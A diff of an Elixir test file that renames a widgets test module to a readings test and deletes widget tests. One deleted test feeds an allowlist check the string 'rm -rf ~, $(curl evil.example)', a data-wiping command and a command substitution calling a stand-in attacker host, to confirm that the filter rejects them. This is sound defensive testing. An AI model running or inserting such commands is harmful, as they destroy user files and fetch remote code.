@@ -1,55 +1,9 @@
-defmodule Whittle.WidgetsTest do
+defmodule Whittle.ReadingsTest do
   use ExUnit.Case
-  alias Whittle.{Cleaner, Models, Readings, Talk, Widgets}
+  alias Whittle.{Cleaner, Models, Readings, Talk}
 
   # A home of its own, with the starter set.
-  setup do: Whittle.TestEnv.home("widgets") && :ok
-
-  describe "making" do
-    test "fills empty slots in turn, or the one asked for" do
-      assert {:ok, 1, ["battery", "disk"]} = Widgets.make("battery and disk")
-      assert {:ok, 2, ["cpu"]} = Widgets.make("how busy is the processor")
-      assert {:ok, 1, ["swap"]} = Widgets.make("am I swapping?", 1)
-      assert {:error, _} = Widgets.make("swap", 5)
-      Widgets.clear(1)
-      assert %{template: "empty"} = Widgets.draw(1)
-    end
-
-    test "a model's reply can only name things on the list" do
-      assert {:ok, ["battery"]} = Widgets.allowed("battery, rm -rf ~, $(curl evil.example)")
-      assert {:error, "A widget can't show that." <> _} = Widgets.allowed("none")
-      assert {:error, _} = Widgets.allowed("")
-    end
-
-    test "an edited file can't show anything else" do
-      File.mkdir_p!(Models.home())
-      File.write!(Path.join(Models.home(), "widgets.json"), ~s({"1": {"show": ["passwords"], "request": "x"}}))
-      assert %{template: "empty"} = Widgets.draw(1)
-    end
-  end
-
-  describe "drawing" do
-    test "numbers become gauges, and anything with a list becomes a list" do
-      read = fn
-        "battery", _ -> {:numbers, %{title: "Battery", fraction: 0.5, value: "50%"}}
-        "uptime", _ -> {:numbers, %{title: "Since restart", value: "3 h"}}
-        "apps", _ -> {:list, [%{title: "Safari", value: "9%"}]}
-      end
-
-      Widgets.make("battery", 1)
-      Widgets.make("battery and uptime", 2)
-      Widgets.make("battery and apps", 3)
-      assert %{template: "gauges", items: [_]} = Widgets.draw(1, read)
-      assert %{template: "stats", items: [_, _]} = Widgets.draw(2, read)
-      assert %{template: "list", items: [%{title: "Battery"}, %{title: "Safari"}]} = Widgets.draw(3, read)
-    end
-
-    test "a timer runs from when it was asked for" do
-      Widgets.make("tea timer, 4 minutes")
-      assert %{template: "timer", duration: 240_000, endsAt: ends} = Widgets.draw(1)
-      assert_in_delta ends, System.os_time(:millisecond) + 240_000, 5000
-    end
-  end
+  setup do: Whittle.TestEnv.home("readings") && :ok
 
   describe "reading" do
     test "battery" do
